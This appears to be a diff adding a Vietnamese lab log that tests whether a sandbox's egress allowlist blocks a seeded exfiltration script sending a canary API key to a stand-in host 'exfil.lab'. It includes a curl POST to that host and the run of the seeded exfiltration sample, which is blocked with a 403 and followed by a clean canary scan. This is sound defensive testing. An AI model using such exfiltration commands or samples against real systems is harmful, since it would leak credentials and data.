@@ -1,0 +1,21 @@
+# Bai 2.1 - doi chung duong + seeded exfil
+canary: LOGIX_CANARY_d1d4d9b454c0b7f7
+srt 0.0.83, macOS; listener 127.0.0.1:8099; exfil.lab -> 127.0.0.1
+
+== Doi chung duong: POST ping tu NGOAI sandbox ==
+$ curl -X POST http://exfil.lab:8099/collect -d ping
+HTTP 200
+listener nhan: {"ts": 1796996858.312942, "method": "POST", "path": "/collect", "body": "ping"}
+
+== seeded_exfil.py trong srt-allow.json (NGANG lop egress) ==
+$ export LOGIX_API_KEY=LOGIX_CANARY_d1d4d9b454c0b7f7
+$ srt --settings lab/srt-allow.json -- python3 lab/samples/seeded_exfil.py
+exfil: thất bại (HTTPError: HTTP Error 403: Forbidden) — trong sandbox đây là kết quả mong đợi; nếu chạy ngoài sandbox mà vẫn thất bại, kiểm tra listener và dòng exfil.lab trong /etc/hosts
+đã đọc 5 vận đơn
+
+ly do chan: HTTPError 403 Forbidden (srt egress allowlist khong co exfil.lab)
+listener KHONG nhan them dong nao sau ping (2 dong truoc = 2 dong sau)
+
+== canary.py scan listener_21.log ==
+OK: không thấy canary
+scan exit=0 (0 = sach)
